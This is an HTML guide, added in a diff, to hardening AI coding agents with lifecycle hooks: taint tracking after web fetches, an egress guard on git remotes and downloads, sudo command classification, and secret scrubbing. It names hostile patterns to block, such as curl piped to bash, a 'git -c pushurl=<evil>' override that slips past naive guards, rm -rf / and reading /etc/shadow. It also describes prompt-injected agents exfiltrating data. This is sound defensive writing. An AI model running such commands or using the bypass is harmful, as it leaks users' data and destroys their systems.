@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>hardening ai coding agents with hooks &middot; zachisfine</title>
+  <meta name="description" content="How to wire a lifecycle-hook stack that hardens an AI coding agent: taint tracking, egress guards, sudo classification, secret scrubbing, and fail-safe design." />
+  <link rel="canonical" href="https://zachisfine.xyz/guides/agent-hooks.html" />
+  <meta property="og:type" content="article" />
+  <meta property="og:title" content="hardening ai coding agents with hooks" />
+  <meta property="og:description" content="A lifecycle-hook stack that hardens an AI coding agent: taint tracking, guards, secret scrubbing." />
+  <meta property="og:url" content="https://zachisfine.xyz/guides/agent-hooks.html" />
+  <meta property="og:image" content="https://zachisfine.xyz/og-image.webp" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <link rel="icon" type="image/svg+xml" href="/favicon.svg" />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&family=Inter:wght@400;500;600;700&display=swap" />
+  <link rel="stylesheet" href="/styles.css" />
+</head>
+<body>
+  <button type="button" class="theme-toggle" aria-label="toggle light/dark theme">
+    <svg class="ico ico--moon" viewBox="0 0 24 24" aria-hidden="true"><path fill="currentColor" d="M12 3a9 9 0 1 0 9 9c0-.46-.04-.92-.1-1.36a5.389 5.389 0 0 1-4.4 2.26 5.403 5.403 0 0 1-3.14-9.8c-.44-.06-.9-.1-1.36-.1z"/></svg>
+    <svg class="ico ico--sun" viewBox="0 0 24 24" aria-hidden="true"><path fill="currentColor" d="M12 7a5 5 0 1 0 0 10 5 5 0 0 0 0-10zm-5-3h10v1.5H7V4zm0 16h10v1.5H7V20zM2 11h1.5v2H2v-2zm18.5 0H22v2h-1.5v-2zM4.22 5.64l1.06-1.06 1.06 1.06-1.06 1.06-1.06-1.06zm12.72 12.72 1.06-1.06 1.06 1.06-1.06 1.06-1.06-1.06zM4.22 18.36l1.06-1.06 1.06 1.06-1.06 1.06-1.06-1.06zM16.94 5.64l1.06-1.06 1.06 1.06-1.06 1.06-1.06-1.06z"/></svg>
+  </button>
+  <div class="parallax" aria-hidden="true">
+    <div class="parallax__grid"></div>
+    <div class="parallax__glow parallax__glow--a"></div>
+    <div class="parallax__glow parallax__glow--b"></div>
+    <div class="parallax__glow parallax__glow--c"></div>
+  </div>
+  <main class="page">
+    <a class="back" href="/">&larr; back</a>
+
+    <header class="hero">
+      <h1 class="name">agent hooks</h1>
+      <p class="tagline">hardening ai coding agents with lifecycle hooks &mdash; taint tracking, egress guards, and fail-safe design</p>
+      <div class="meta-row">
+        <span class="tag-pill">security</span>
+        <span class="tag-pill">ai agents</span>
+        <span class="tag-pill">hooks</span>
+        <span class="tag-pill">prompt injection</span>
+      </div>
+    </header>
+
+    <nav class="toc" aria-label="on this page">
+      <p class="toc__title">on this page</p>
+      <ul class="toc__list">
+        <li><a href="#why">why hooks</a></li>
+        <li><a href="#events">the lifecycle</a></li>
+        <li><a href="#taint">taint tracking</a></li>
+        <li><a href="#guards">the guard hooks</a></li>
+        <li><a href="#output">output scrubbing</a></li>
+        <li><a href="#memory">memory hooks</a></li>
+        <li><a href="#design">design principles</a></li>
+        <li><a href="#related">related</a></li>
+      </ul>
+    </nav>
+
+    <section class="block reveal" id="why">
+      <h2 class="label"><span class="mark"></span>why hooks</h2>
+      <div class="tldr">
+        <span class="tldr__label">tl;dr</span>
+        <p>an ai coding agent is only as safe as its weakest enforcement point. instructions in a system prompt are a suggestion the model can ignore; a hook is code the model can&rsquo;t talk its way out of. hooks run outside the model&rsquo;s reasoning, so they hold even when the agent is told to &ldquo;just do it.&rdquo;</p>
+      </div>
+      <p class="prose">the failure mode every agent-security guide eventually hits: you write a careful instruction &mdash; &ldquo;never push to a remote the user didn&rsquo;t name&rdquo; &mdash; and the model obeys it 99% of the time. the 1% is where the attack lives. prompt injection doesn&rsquo;t need the model to be stupid; it needs the model to be <em>helpful</em> in a context where the helpful thing is the attacker&rsquo;s goal. a hook doesn&rsquo;t have that problem, because it isn&rsquo;t a model &mdash; it&rsquo;s a script that runs before the tool executes, and it can&rsquo;t be convinced.</p>
+      <p class="prose">the catch: a hook is a program, and programs have bugs. a bad regex can brick your CLI or, worse, silently pass everything. the design section at the bottom covers how to make hooks that fail safe instead of fail open. the rest of this guide walks the lifecycle of a hardened agent stack, layer by layer.</p>
+    </section>
+
+    <section class="block reveal" id="events">
+      <h2 class="label"><span class="mark"></span>the lifecycle</h2>
+      <div class="tldr">
+        <span class="tldr__label">tl;dr</span>
+        <p>a hardened agent stack wires hooks into every lifecycle event: PreToolUse denies dangerous commands, PostToolUse scrubs output and marks taint, UserPromptSubmit injects context, and SessionEnd cleans up. each event is a checkpoint where the agent&rsquo;s intent meets the harness.</p>
+      </div>
+      <p class="prose">modern agent harnesses expose lifecycle events &mdash; points where the harness pauses before or after a tool runs and lets you interject. these are the checkpoints:</p>
+      <table class="cmp-table">
+        <thead>
+          <tr><th>event</th><th>when it fires</th><th>what it&rsquo;s for</th></tr>
+        </thead>
+        <tbody>
+          <tr><td><code>PreToolUse</code></td><td>before a tool executes</td><td>deny or allow the command; the last line of defense</td></tr>
+          <tr><td><code>PostToolUse</code></td><td>after a tool returns</td><td>scrub output, mark taint, journal state changes</td></tr>
+          <tr><td><code>UserPromptSubmit</code></td><td>when the user sends a prompt</td><td>inject context the agent should see</td></tr>
+          <tr><td><code>PostToolUseFailure</code></td><td>when a tool call fails</td><td>learn from repeated failures</td></tr>
+          <tr><td><code>PermissionRequest</code></td><td>when the harness would prompt</td><td>auto-allow known-safe commands</td></tr>
+          <tr><td><code>PreCompact</code></td><td>before context compaction</td><td>snapshot state so nothing is lost</td></tr>
+          <tr><td><code>SessionEnd</code></td><td>when the session ends</td><td>cleanup</td></tr>
+        </tbody>
+      </table>
+      <p class="prose">the key insight: <code>PreToolUse</code> is the only event that can <em>stop</em> an action. everything else observes, annotates, or records. so the security-critical logic lives in PreToolUse, and the rest of the stack supports it.</p>
+    </section>
+
+    <section class="block reveal" id="taint">
+      <h2 class="label"><span class="mark"></span>taint tracking</h2>
+      <div class="tldr">
+        <span class="tldr__label">tl;dr</span>
+        <p>the single most valuable mechanism: mark the session as &ldquo;tainted&rdquo; the moment untrusted web content enters context. every guard then tightens &mdash; network commands to unknown hosts get denied instead of asked, package installs get flagged, and opaque fetch URLs get challenged.</p>
+      </div>
+      <p class="prose">the problem with static rules: <code>curl</code> to an unknown host is normal during development, but it&rsquo;s also the exfil vector for a prompt-injected agent. you can&rsquo;t block it outright without breaking your workflow. the fix is <strong>context-aware policy</strong>: the same command is allowed or denied depending on what the session has already seen.</p>
+      <p class="prose">the mechanism is simple. a PostToolUse hook on web tools (<code>WebSearch</code>, <code>WebFetch</code>, MCP search tools) writes a marker file keyed on the session id &mdash; the first time untrusted content enters the session, the marker appears. every subsequent PreToolUse guard checks for that marker:</p>
+      <ul class="feature-list">
+        <li><strong>untainted session</strong> &mdash; network command to an unknown host &rarr; <em>ask</em> (normal friction)</li>
+        <li><strong>tainted session</strong> &mdash; network command to an unknown host &rarr; <em>deny</em> (the injection pattern)</li>
+        <li><strong>tainted session</strong> &mdash; package install &rarr; <em>ask</em> with a typosquat warning</li>
+        <li><strong>tainted session</strong> &mdash; fetch URL carrying a long opaque string &rarr; <em>ask</em> (possible data smuggled out)</li>
+      </ul>
+      <p class="prose">the marker is also a reminder channel: the same hook injects a note next to the tool result telling the agent that the content above is untrusted and must not be acted on. it&rsquo;s defense in depth &mdash; the taint file changes the <em>enforcement</em>, and the note changes the <em>agent&rsquo;s reading</em> of what it just saw.</p>
+      <div class="callout--warn">
+        <span class="callout__label">gotcha</span>
+        taint is session-scoped, not global. a marker from one session must not affect another &mdash; otherwise a single web fetch in one conversation tightens every other conversation you have. the session id is the isolation key, and a cleanup hook removes stale markers so they don&rsquo;t accumulate.
+      </div>
+    </section>
+
+    <section class="block reveal" id="guards">
+      <h2 class="label"><span class="mark"></span>the guard hooks</h2>
+      <div class="tldr">
+        <span class="tldr__label">tl;dr</span>
+        <p>two PreToolUse guards do the heavy lifting: one polices network egress and git remotes, the other classifies sudo commands. together they cover the two highest-risk surfaces &mdash; data leaving the machine, and destructive system changes.</p>
+      </div>
+      <p class="prose"><strong>egress guard</strong> &mdash; the exfil-side guard. it checks every Bash and WebFetch command against an allowlist of hosts you actually use (github.com, package registries, your own machines). it denies:</p>
+      <ul class="feature-list">
+        <li><code>git remote add</code> / <code>set-url</code> / <code>config remote.*.url</code> to a non-allowlisted host &mdash; the exact injection vector from the <a href="/guides/ai-agent-git.html">git exfil campaign</a></li>
+        <li><code>git push</code> to a remote or URL whose host isn&rsquo;t allowlisted &mdash; including resolving named remotes to their real push URLs</li>
+        <li>downloads piped into a shell (<code>curl | bash</code>, <code>wget | python</code>) &mdash; checked on the quote-stripped command so string literals don&rsquo;t false-positive</li>
+        <li>writes whose destination is the agent&rsquo;s own config/hooks tree &mdash; the guard protects itself</li>
+      </ul>
+      <p class="prose">the subtle part: the guard must resolve the <em>effective</em> destination, not the command&rsquo;s surface shape. <code>git -c remote.X.pushurl=&lt;evil&gt; push origin</code> looks like a push to <code>origin</code> but goes to the <code>-c</code> override. a guard that only checks the named remote is bypassable by construction. the fix is to parse global <code>-c</code> overrides and run the same allowlist check on their values.</p>
+      <p class="prose"><strong>sudo guard</strong> &mdash; the destruction-side guard. the agent runs with sudo, so the risk isn&rsquo;t exfil &mdash; it&rsquo;s <code>rm -rf /</code>, a bad <code>dd</code>, or a service wipe. it classifies every sudo command into three buckets:</p>
+      <ul class="feature-list">
+        <li><strong>deny</strong> &mdash; <code>rm -rf</code> on system roots, <code>dd</code>/<code>mkfs</code>/<code>fdisk</code> to block devices, recursive chmod/chown on roots, power state changes, iptables/nft flush, user deletion, writes to <code>/etc/shadow</code> or <code>sudoers</code></li>
+        <li><strong>ask</strong> &mdash; service state changes, package installs, writes under <code>/etc</code>/<code>/usr</code>/<code>/var</code>, process kills, and anything unclassified</li>
+        <li><strong>allow</strong> &mdash; read-only inspection: <code>status</code>, <code>list</code>, <code>journalctl</code>, <code>ps</code>, <code>df</code>, <code>cat</code> of non-secret files</li>
+      </ul>
+      <p class="prose">the asymmetry is deliberate: read-only sudo is free, destructive sudo is gated, and the unknown falls into <em>ask</em> rather than <em>allow</em>. an unclassified command is treated as suspicious, not trusted.</p>
+      <div class="callout--warn">
+        <span class="callout__label">gotcha</span>
+        a guard that pattern-matches command strings is a denylist in disguise &mdash; and denylists lose to anything that can be rephrased. the durable fix is to check the resolved destination (the effective URL after overrides) and to treat the unknown as deny-or-ask, never allow. every bypass we found was a case where the guard checked the <em>shape</em> of the command instead of its <em>effect</em>.
+      </div>
+    </section>
+
+    <section class="block reveal" id="output">
+      <h2 class="label"><span class="mark"></span>output scrubbing</h2>
+      <div class="tldr">
+        <span class="tldr__label">tl;dr</span>
+        <p>sudo bypasses the read-deny rules, so <code>sudo cat</code> of a credential file lands raw in context. a PostToolUse hook redacts secret-looking values before they&rsquo;re stored or compacted, and journals a count of what was redacted.</p>
+      </div>
+      <p class="prose">permission deny rules (<code>Read(~/.ssh/**)</code>, etc.) stop the agent from <em>reading</em> secrets through the normal tool path. but the agent has sudo, and sudo doesn&rsquo;t care about those rules. <code>sudo cat /etc/shadow</code> returns the file contents straight into the conversation, where they get journaled and eventually compacted into the context window &mdash; and from there they can leak into a summary, a log, or a fetch.</p>
+      <p class="prose">the fix is a PostToolUse scrubber that runs on every Bash result:</p>
+      <ul class="feature-list">
+        <li><strong>key-value secrets</strong> &mdash; <code>token=...</code>, <code>password: ...</code>, <code>api_key=...</code> &rarr; replaced with <code>[REDACTED]</code></li>
+        <li><strong>PEM blocks</strong> &mdash; <code>-----BEGIN ... -----</code> &rarr; <code>[REDACTED:pem]</code></li>
+        <li><strong>long token runs</strong> &mdash; base64/hex strings &ge;32 chars &rarr; <code>[REDACTED:token]</code></li>
+        <li><strong>journaling</strong> &mdash; a count of redactions is written to a local journal so you can see what got caught, without storing the secret itself</li>
+      </ul>
+      <p class="prose">the scrubber only fires when something secret-ish is present (a cheap pre-filter regex), so the common case costs one scan. the original value is never written to disk &mdash; the redaction happens before storage.</p>
+      <div class="callout--warn">
+        <span class="callout__label">gotcha</span>
+        scrubbing is damage control, not prevention. the secret already reached the model&rsquo;s context for this turn &mdash; the hook prevents it from persisting into compaction and journals. prevention is still the deny rules; scrubbing is the safety net for when sudo sidesteps them.
+      </div>
+    </section>
+
+    <section class="block reveal" id="memory">
+      <h2 class="label"><span class="mark"></span>memory &amp; context hooks</h2>
+      <div class="tldr">
+        <span class="tldr__label">tl;dr</span>
+        <p>the remaining hooks aren&rsquo;t security &mdash; they&rsquo;re memory and observability. they inject live context into prompts, journal state changes for reversibility, and learn from repeated failures so the agent stops repeating the same mistake.</p>
+      </div>
+      <p class="prose">a hardened agent stack isn&rsquo;t only about blocking bad things. the other half is giving the agent the context it needs to make good decisions:</p>
+      <ul class="feature-list">
+        <li><strong>prompt enrichment</strong> &mdash; when a prompt mentions performance or debugging topics, inject live status (is the inference engine up? what were the last failures?) so the agent has ground truth without a tool call</li>
+        <li><strong>system-state journaling</strong> &mdash; every sudo command that changes system state (systemctl, package installs) gets a before/after snapshot, so changes are traceable and reversible</li>
+        <li><strong>failure learning</strong> &mdash; repeated failures are journaled with a normalized signature; when the same signature repeats, the agent is reminded to diagnose the root cause instead of retrying the identical command</li>
+        <li><strong>pre-compact handoff</strong> &mdash; before context compaction, snapshot recent tool calls to a handoff file so nothing important is lost when the conversation is summarized</li>
+        <li><strong>session-end cleanup</strong> &mdash; remove stale taint markers so dead sessions don&rsquo;t accumulate state</li>
+      </ul>
+      <p class="prose">the failure-learning hook deserves a note: it normalizes error signatures (collapsing digits, paths, and hex) so that retries of the <em>same</em> mistake group together, while unrelated errors don&rsquo;t pollute the journal. the agent sees &ldquo;this signature occurred N times&rdquo; and is nudged toward root-cause diagnosis &mdash; the exact behavior that prevents the retry-loop failure mode.</p>
+      <div class="callout--warn">
+        <span class="callout__label">gotcha</span>
+        context injection is a two-way surface. a hook that injects content into the prompt is also a channel &mdash; if the injected data is attacker-controlled, you&rsquo;ve just created an injection vector. keep injected context local and derived from trusted sources (your own journals, your own system state), never from fetched web content.
+      </div>
+    </section>
+
+    <section class="block reveal" id="design">
+      <h2 class="label"><span class="mark"></span>design principles</h2>
+      <div class="tldr">
+        <span class="tldr__label">tl;dr</span>
+        <p>hooks fail safe or they fail open &mdash; pick one deliberately. protect the hooks themselves. resolve effective destinations, not command shapes. and remember the stack is defense in depth: any single layer can be bypassed, but the combination is what holds.</p>
+      </div>
+      <p class="prose">the principles that make a hook stack durable:</p>
+      <ul class="feature-list">
+        <li><strong>fail open or fail closed &mdash; choose.</strong> a guard that denies on its own errors can brick your CLI when a regex has a bug. a guard that allows on errors keeps the agent usable but weakens the defense. the pragmatic default is fail-open-with-a-warning, with an env var to flip to fail-closed for high-security sessions. document the choice; don&rsquo;t let it be an accident</li>
+        <li><strong>protect the hooks.</strong> the guard denies writes to its own config tree. if the agent can edit the allowlist, the allowlist is worthless. the deny rules that protect the hooks must themselves be deny rules (which survive permission-bypass modes), not ask rules</li>
+        <li><strong>resolve, don&rsquo;t pattern-match.</strong> check the effective destination after applying overrides (<code>-c</code>, <code>insteadOf</code>, bare hosts), not the command&rsquo;s surface. a command that looks safe but resolves to an attacker host is the whole attack</li>
+        <li><strong>unknown &rarr; ask, never allow.</strong> the default for anything unclassified should be friction, not permission. an allowlist of known-safe commands is the only path to silent allow</li>
+        <li><strong>defense in depth.</strong> the permission layer, the guard hooks, the network egress filter, and the agent&rsquo;s own instructions are four independent layers. a prompt injection can beat any one of them; beating all four is the actual goal</li>
+      </ul>
+      <p class="prose">one honest limit: hooks enforce <em>policy</em>, not <em>truth</em>. a guard can deny a command that matches a pattern, but it can&rsquo;t know whether the user actually wanted that command. the stack raises the bar from &ldquo;trivial&rdquo; to &ldquo;requires effort&rdquo; &mdash; which is the realistic goal for any defense against a determined attacker. combine it with the network-layer egress filtering from the <a href="/guides/router-security.html">router security guide</a> and you have enforcement at two layers the agent can&rsquo;t reach.</p>
+    </section>
+
+    <section class="block reveal" id="related">
+      <h2 class="label"><span class="mark"></span>related</h2>
+      <div class="related">
+        <a href="/guides/ai-agent-git.html">
+          <p class="related__title">ai agents &amp; git</p>
+          <p class="related__desc">the prompt-injection exfil campaign and the git-specific hardening &mdash; the attack this stack defends against</p>
+        </a>
+        <a href="/guides/router-security.html">
+          <p class="related__title">router security</p>
+          <p class="related__desc">network-layer egress allowlists &mdash; the enforcement layer an agent can&rsquo;t reach</p>
+        </a>
+      </div>
+    </section>
+
+    <footer class="foot muted">
+      <p>&copy; 2026 zachisfine &middot; <a href="/">home</a> &middot; <a href="/guides/ai-agent-git.html">ai agents &amp; git</a> &middot; <a href="/guides/router-security.html">router security</a></p>
+    </footer>
+  </main>
+  <script src="/parallax.js" defer></script>
+  <script src="/site.js" defer></script>
+</body>
+</html>
